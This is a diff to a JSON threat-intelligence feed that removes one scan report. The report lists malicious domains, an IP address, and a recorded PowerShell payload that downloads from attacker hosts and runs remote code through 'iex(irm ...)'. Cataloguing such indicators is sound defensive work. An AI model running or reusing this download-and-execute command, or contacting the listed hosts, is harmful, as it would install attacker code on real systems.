@@ -6744,31 +6744,5 @@
     ],
     "ReportId": "cmxm6i8zh01ax0omlchen9zf4",
     "ScannedAt": "2026-12-13T18:30:12.050000+00:00"
-  },
-  {
-    "UrlDomain": "gccexploration.com",
-    "DeliveryUrl": [
-      "ballardinteractive.com"
-    ],
-    "PayloadUrl": [
-      "https://ballardinteractive.com/OT",
-      "https://nersdeoyioyrpr.com/h"
-    ],
-    "IP": [
-      "92.205.185.16"
-    ],
-    "Related": [
-      {
-        "Value": "nersdeoyioyrpr.com",
-        "Type": "payload download"
-      }
-    ],
-    "Payload": "iwr https://ballardinteractive[.]com/OT -UseBasicParsing | Out-Null;iex(irm nersdeoyioyrpr[.]com/h);exit",
-    "ResolvedDownloadUrl": [
-      "https://ballardinteractive.com/OT",
-      "https://nersdeoyioyrpr.com/h"
-    ],
-    "ReportId": "cmxlx6w7008qc0omlgy9fd9f3",
-    "ScannedAt": "2026-12-13T14:09:25.638000+00:00"
   }
 ]
